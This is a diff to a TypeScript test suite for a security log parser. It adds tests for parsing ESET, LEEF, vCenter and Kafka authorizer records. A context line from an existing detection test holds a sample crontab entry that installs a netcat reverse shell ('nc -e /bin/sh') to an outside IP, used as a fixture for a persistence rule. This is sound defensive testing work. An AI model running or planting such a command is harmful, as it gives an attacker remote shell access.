@@ -4639,7 +4639,7 @@ const covered = new Set<string>();
   // to "fix" it would be the same defect wearing a fix's clothes. Recorded as
   // debt until a real ShareFile schema is in hand, held to the same standard.
   const OPEN_CEILING = 2;    // may only shrink
-  const FIXED_FLOOR = 177;    // may only grow
+  const FIXED_FLOOR = 182;    // may only grow
   ok(open <= OPEN_CEILING,
     `3t: unfixed confirmed defects ${open} <= ceiling ${OPEN_CEILING} (raise it only when newly-confirmed debt is accepted deliberately)`);
   ok(fixed >= FIXED_FLOOR,
@@ -6518,6 +6518,75 @@ const covered = new Set<string>();
   const realCron = "Aug 20 03:05:11 host crontab[9422]: (root) REPLACE (root) -- entry: */5 * * * * nc -e /bin/sh 203.0.113.66 4444";
   ok(firesOn("Linux Cron Persistence - Crontab Modified", realCron) === true,
     `3cd: a crontab installing a netcat reverse shell still fires`);
+}
+
+// ── 3ce. Four records that named themselves and were not heard ─────────────
+{
+  // ESET writes `threat_name=`, and the capture required `threat` to be
+  // followed immediately by = or : — so the underscore made it miss, and the
+  // message then ASSERTED `threat=none`. That is not an absence but a claim: a
+  // Trojan detection reporting that there was no threat. `level` reads the same
+  // variable, so it filed at info too.
+  const eset: any = parseLogLine('<134>Aug 20 14:22:00 esetsrv ESET: event_type=Threat_Event ipv4=10.4.9.22 hostname=WKS-22 threat_type=Trojan threat_name=Win32/Agent.ABC scanner_id="On-demand scanner" object_uri="C:\\Users\\jrivera\\Downloads\\invoice.exe" action_taken="cleaned by deleting" username="ACME\\jrivera"');
+  ok(!/threat=none/.test(String(eset?.message ?? "")),
+    `3ce: a detection does not report that there was no threat (got ${eset?.message})`);
+  ok(eset?.fields?.threatName === "Win32/Agent.ABC" && eset?.level === "error",
+    `3ce: the threat ESET named, at the level a Trojan deserves (got ${eset?.level} ${eset?.fields?.threatName})`);
+  ok(/C:\\Users\\jrivera\\Downloads\\invoice\.exe/.test(String(eset?.message ?? "")),
+    `3ce: object_uri is where it was found (got ${eset?.message})`);
+  ok(!/\w+=\s(?:\w+=|$)/.test(String(eset?.message ?? "")),
+    `3ce: no empty assignments (got ${eset?.message})`);
+  // An ESET line with no readable action must NOT claim the threat was allowed.
+  const esetQuiet: any = parseLogLine('<134>Aug 20 14:23:00 esetsrv ESET: event_type=FirewallAggregated_Event ipv4=10.4.9.23 hostname=WKS-23 source_uuid=9f2c');
+  ok(esetQuiet?.action !== "allow",
+    `3ce: an anti-malware product does not report "allow" by default (got ${esetQuiet?.action})`);
+
+  // LEEF: `sev` is a NUMBER on its own 1-10 scale, and the fallback message was
+  // the vendor and the event id.
+  const leef: any = parseLogLine("LEEF:2.0|Trend Micro|Deep Security Agent|20.0.0.1|4000000|" +
+    ["cat=Intrusion Prevention", "name=Apache Struts OGNL Injection", "sev=8",
+     "src=203.0.113.7", "dst=10.4.2.20", "dstPort=443", "act=IDS:Reset", "proto=tcp"].join("\t"));
+  ok(/Apache Struts OGNL Injection/.test(String(leef?.message ?? "")),
+    `3ce: the signature LEEF named is the message, not the vendor and an id (got ${leef?.message})`);
+  ok(leef?.level === "error",
+    `3ce: sev=8 on LEEF's own 1-10 banding is high (got ${leef?.level})`);
+  // …and the low end of that scale must stay low, or the banding is decoration.
+  const leefLow: any = parseLogLine("LEEF:2.0|Trend Micro|Deep Security Agent|20.0.0.1|4000001|" +
+    ["cat=System", "name=Agent heartbeat", "sev=2", "src=10.4.2.20"].join("\t"));
+  ok(leefLow?.level === "info",
+    `3ce: sev=2 is not an alert (got ${leefLow?.level})`);
+  // A LEEF record that DOES carry msg= keeps its original message shape.
+  const leefMsg: any = parseLogLine("LEEF:2.0|IBM|QRadar|1.0|9001|" +
+    ["msg=Authentication failed", "sev=5", "src=10.1.1.5"].join("\t"));
+  ok(/Authentication failed/.test(String(leefMsg?.message ?? "")),
+    `3ce: msg= still wins when present (got ${leefMsg?.message})`);
+
+  // vCenter writes its audit trail as a bracketed sequence and none of it was
+  // read: `message` was the raw line and `user` stayed empty.
+  const vc: any = parseLogLine('<166>2026-08-20T14:02:00.114Z vcsa01 vpxd 2261 - -  Event [1234567] [1-1] [2026-08-20T14:02:00.114Z] [vim.event.PermissionAddedEvent] [info] [VSPHERE.LOCAL\\svc-backup] [Datacenter-DC1] [1234567] [Permission created for VSPHERE.LOCAL\\svc-backup on Datacenter-DC1, role Administrator, propagating true]');
+  ok(vc?.user === "VSPHERE.LOCAL\\svc-backup",
+    `3ce: vCenter names the principal who acted (got ${vc?.user})`);
+  ok(vc?.fields?.operation === "PermissionAddedEvent" && vc?.fields?.targetObject === "Datacenter-DC1",
+    `3ce: the event type and the object are columns (got ${JSON.stringify(vc?.fields)})`);
+  ok(vc?.level === "warn" && /role Administrator/.test(String(vc?.message ?? "")),
+    `3ce: granting Administrator on a datacenter is not routine (got ${vc?.level})`);
+  // An ordinary vpxd event stays at info.
+  const vcQuiet: any = parseLogLine('<166>2026-08-20T14:03:00.114Z vcsa01 vpxd 2261 - -  Event [1234568] [1-1] [2026-08-20T14:03:00.114Z] [vim.event.VmPoweredOnEvent] [info] [VSPHERE.LOCAL\\ops] [prod-web-01] [1234568] [prod-web-01 on host esx-04 in DC1 is powered on]');
+  ok(vcQuiet?.level === "info" && vcQuiet?.user === "VSPHERE.LOCAL\\ops",
+    `3ce: powering on a VM is not a permission change (got ${vcQuiet?.level})`);
+
+  // kafka.authorizer.logger writes one fixed sentence and nothing spoke it —
+  // no `src=`, no `user=`, no `msg=` for the generic extractors to find.
+  const kf: any = parseLogLine("<134>Aug 20 14:10:00 kafka-1 kafka-authorizer: [2026-08-20 14:10:00,114] INFO Principal = User:svc-etl is Denied Operation = Read from host = 203.0.113.66 on resource = Topic:LITERAL:payments-pii for request = Fetch with resourceRefCount = 1 (kafka.authorizer.logger)");
+  ok(kf?.sourceIp === "203.0.113.66" && kf?.level === "warn",
+    `3ce: a denied read states where it came from (got ${kf?.sourceIp}/${kf?.level})`);
+  ok(kf?.user === "svc-etl",
+    `3ce: the principal is the account, not "User:" plus the account (got ${kf?.user})`);
+  ok(kf?.fields?.outcome === "failure" && kf?.fields?.targetObject === "Topic:LITERAL:payments-pii",
+    `3ce: the topic denied and the outcome are columns (got ${JSON.stringify(kf?.fields)})`);
+  const kfOk: any = parseLogLine("<134>Aug 20 14:11:00 kafka-1 kafka-authorizer: [2026-08-20 14:11:00,114] DEBUG Principal = User:svc-etl is Allowed Operation = Read from host = 10.4.2.9 on resource = Topic:LITERAL:events for request = Fetch with resourceRefCount = 1 (kafka.authorizer.logger)");
+  ok(kfOk?.fields?.outcome === "success" && kfOk?.level !== "warn",
+    `3ce: an allowed read is not a denial (got ${kfOk?.level}/${JSON.stringify(kfOk?.fields?.outcome)})`);
 }
 
 console.log(`\n${passed} passed, ${failed} failed`);
